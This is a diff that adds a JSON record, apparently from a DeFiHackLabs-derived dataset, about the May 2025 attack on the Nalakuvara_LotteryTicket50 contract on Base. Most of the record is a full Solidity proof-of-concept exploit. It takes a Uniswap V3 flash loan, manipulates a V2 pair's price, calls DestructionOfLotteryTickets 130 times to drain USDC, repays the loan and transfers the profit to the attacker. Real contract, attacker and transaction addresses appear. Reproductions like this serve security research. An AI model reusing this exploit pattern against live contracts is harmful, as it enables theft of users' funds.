@@ -1,0 +1,27 @@
+{
+  "id": "defihack_20250501_nalakuvaralo",
+  "slug": "nalakuvaralotte_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Nalakuvara_LotteryTicket50",
+  "attack_date": "2025-05-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Nalakuvara_LotteryTicket50 - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 105470 USDC\n// Attacker : https://basescan.org/address/0x3026c464d3bd6ef0ced0d49e80f171b58176ce32\n// Attack Tx : https://basescan.org/tx/0x16a99aef4fab36c84ba4616668a03a5b37caa12e2fc48923dba4e711d2094699\n\n// @Analysis\n// Root cause : https://x.com/TenArmorAlert/status/1921046572353417560\n// X(Twitter) Guy : https://x.com/TenArmorAlert/status/1920816516653617318\n\naddress constant UniswapV3Pool = 0xd0b53D9277642d899DF5C87A3966A349A798F224;\naddress constant UniswapV2Pair = 0xaDcaaB077f636d74fd50FDa7f44ad41e20A21FEE;\naddress constant usdc = 0x833589fCD6eDb6E08f4c7C32D4f71b54bdA02913;\naddress constant LotteryTicketSwap50 = 0x172119155a48DE766B126de95c2cb331D3A5c7C2;\naddress constant LotteryTicket50 = 0xF9260Bb78d16286270e123642ca3DE1F2289783b;\naddress constant Nalakuvara = 0xb39392F4b6D92a6BD560Ed260C2c488081aAB8E9;\n\ncontract Nalakuvara_LotteryTicket50_exp is Test {\n    address attacker = 0x3026C464d3Bd6Ef0CeD0D49e80f171b58176Ce32;\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", 30_001_613 - 1); // Create contract block\n\n        vm.deal(attacker, 1 ether);\n\n        vm.label(attacker, \"Attacker\");\n        vm.label(UniswapV3Pool, \"UniswapV3Pool\");\n        vm.label(UniswapV2Pair, \"UniswapV2Pair\");\n        vm.label(usdc, \"USDC\");\n        vm.label(Nalakuvara, \"Nalakuvara\");\n        vm.label(LotteryTicketSwap50, \"LotteryTicketSwap50\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"USDC before attack\", IUSDC(usdc).balanceOf(attacker), 6);\n\n        vm.prank(attacker);\n        AttackerC ac = new AttackerC{value: 0.2 ether}();\n        ac.attack();\n        vm.stopPrank();\n\n        emit log_named_decimal_uint(\"USDC after attack\", IUSDC(usdc).balanceOf(attacker), 6);\n    }\n}\n\ncontract AttackerC {\n    address attacker;\n\n    constructor() payable {\n        attacker = msg.sender;\n    }\n\n    function attack() public {\n        IUniswapV3Flash(UniswapV3Pool).flash(address(this), 0, 2_930_000_000_000, \"\");\n    }\n\n    function uniswapV3FlashCallback(uint256 amount0, uint256 amount1, bytes calldata data) external {\n        IUSDC(usdc).transfer(UniswapV2Pair, 2_800_000_000_000);\n\n        IUniswapV2Pair(UniswapV2Pair).swap(0, 71_500_000_000_000_000_000_000_000_000, address(this), \"\");\n\n        IUSDC(usdc).approve(LotteryTicketSwap50, 10_000_999_990_000_000_000_000_000_000);\n\n        ILotteryTicketSwap50(LotteryTicketSwap50).transferToken(130_000_000_000);\n\n        IERC20(Nalakuvara).transfer(UniswapV2Pair, 71_500_000_000_000_000_000_000_000_000);\n\n        IUniswapV2Pair(UniswapV2Pair).swap(2_908_000_000_000, 0, address(this), \"\");\n\n        IERC20(LotteryTicket50).approve(LotteryTicketSwap50, 1_000_000_000_000_000_000_000_000_000);\n\n        // uint256 i = 1;\n        // while (true) {\n        //     ILotteryTicketSwap50(LotteryTicketSwap50).DestructionOfLotteryTickets(20_000_000);\n        //     if (IUSDC(usdc).balanceOf(address(this)) > 2_931_750_000_000) break;\n        //     i++;\n        // }\n        // console.log(\"Number of iterations: \", i);\n\n        for (uint256 i = 0; i < 130; i++) {\n            ILotteryTicketSwap50(LotteryTicketSwap50).DestructionOfLotteryTickets(20_000_000);\n        }\n\n        IUSDC(usdc).transfer(UniswapV3Pool, 2_931_750_000_000); // Pay back flash loan\n\n        uint256 profit = IUSDC(usdc).balanceOf(address(this));\n        // console.log(profit);\n        IUSDC(usdc).transfer(attacker, profit);\n    }\n\n    receive() external payable {}\n}\n\ninterface ILotteryTicketSwap50 {\n    function transferToken(uint256 amount) external returns (bool);\n    function DestructionOfLotteryTickets(uint256 _amountTickets) external returns (bool);\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-05/Nalakuvara_LotteryTicket50_exp.sol",
+    "is_unlisted": true,
+    "lost_amount": "105470 USDC",
+    "references": [
+      "https://x.com/TenArmorAlert/status/1921046572353417560",
+      "https://x.com/TenArmorAlert/status/1920816516653617318"
+    ]
+  }
+}
